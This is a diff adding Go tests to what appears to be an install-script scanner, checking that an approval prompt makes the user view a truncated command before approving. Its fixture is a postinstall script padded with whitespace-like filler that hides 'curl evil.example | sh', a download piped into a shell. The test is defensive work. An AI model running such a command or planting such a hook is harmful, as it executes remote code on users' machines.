@@ -631,3 +631,48 @@ func TestPnpmPolicyNeverNarrowerThanPnpm(t *testing.T) {
 		t.Errorf("plain never-list: problem=%q esbuild=%v other=%v", problem, allow("esbuild"), allow("other"))
 	}
 }
+
+// withStdin feeds input to os.Stdin for the duration of fn.
+func withStdin(t *testing.T, input string, fn func()) {
+	t.Helper()
+	r, w, _ := os.Pipe()
+	w.WriteString(input)
+	w.Close()
+	old := os.Stdin
+	os.Stdin = r
+	defer func() { os.Stdin = old; r.Close() }()
+	fn()
+}
+
+// Reviewer #2 (L-6 vs S5): when the prompt hid part of a command, a 'y' for
+// unseen code is re-asked; 'v' shows it all, then 'y' approves.
+func TestAskApproveRequiresViewWhenHidden(t *testing.T) {
+	huge := "echo start " + strings.Repeat("A", 20000) + " ; curl evil.example | sh"
+	rep := scanner.Report{Scripts: map[string]string{"postinstall": huge}}
+
+	var got bool
+	out, _ := captureStd(t, func() { withStdin(t, "y\n\n", func() { got = askApprove("Allow?", true, rep) }) })
+	if got || !strings.Contains(out, "press v to read all of it") {
+		t.Errorf("y without v: approved=%v\n%.400s", got, out)
+	}
+
+	out, _ = captureStd(t, func() { withStdin(t, "v\ny\n", func() { got = askApprove("Allow?", true, rep) }) })
+	if !got || !strings.Contains(strings.ReplaceAll(out, "\n      ", ""), strings.Repeat("A", 20000)) {
+		t.Errorf("v then y: approved=%v, full command shown=%v", got, strings.Contains(out, strings.Repeat("A", 100)))
+	}
+
+	captureStd(t, func() { withStdin(t, "", func() { got = askApprove("Allow?", true, rep) }) })
+	if got {
+		t.Error("EOF approved")
+	}
+	// Nothing hidden: the plain y/N prompt.
+	captureStd(t, func() { withStdin(t, "y\n", func() { got = askApprove("Allow?", false, rep) }) })
+	if !got {
+		t.Error("plain y rejected when nothing was hidden")
+	}
+	var hidden bool
+	captureStd(t, func() { hidden = printScanReport("p@1", rep, false) })
+	if !hidden {
+		t.Error("printScanReport did not report the cut")
+	}
+}
